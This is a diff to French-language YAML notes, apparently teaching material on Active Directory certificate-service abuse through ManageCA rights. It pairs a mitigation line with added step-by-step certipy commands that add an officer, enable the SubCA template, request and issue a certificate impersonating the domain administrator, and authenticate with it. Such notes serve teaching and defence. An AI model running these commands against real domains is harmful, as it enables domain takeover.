@@ -50,5 +50,7 @@ sections:
       - "**Parade** : restreindre ManageCA aux vrais administrateurs de la CA, auditer la liste des officiers."
   - titre: Outils
     points:
-      - "`certipy ca -ca REDFISH-CA -add-officer user` puis demande `SubCA`, approbation et émission avec `certipy req -retrieve ...`."
-      - "`certipy find` affiche les droits ManageCA/ManageCertificates par utilisateur."
+
+      - "`certipy find -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -text -stdout` — droits `ManageCA` / `ManageCertificates` sur l'objet CA ; avec ManageCA : `certipy ca -u utilisateur@domaine.lab -p mdp -target ca01.domaine.lab -ca REDFISH-CA -add-officer utilisateur`."
+      - "`certipy ca -u utilisateur@domaine.lab -p mdp -target ca01.domaine.lab -ca REDFISH-CA -enable-template SubCA` puis `certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template SubCA -upn administrateur@domaine.lab -sid S-1-5-21-…-500` — demande en attente, noter l'ID."
+      - "`certipy ca -u utilisateur@domaine.lab -p mdp -target ca01.domaine.lab -ca REDFISH-CA -issue-request <ID>` puis `certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -retrieve <ID>` ; enfin `certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10`. Avec seulement ManageCertificates : approuver une demande déjà en file."
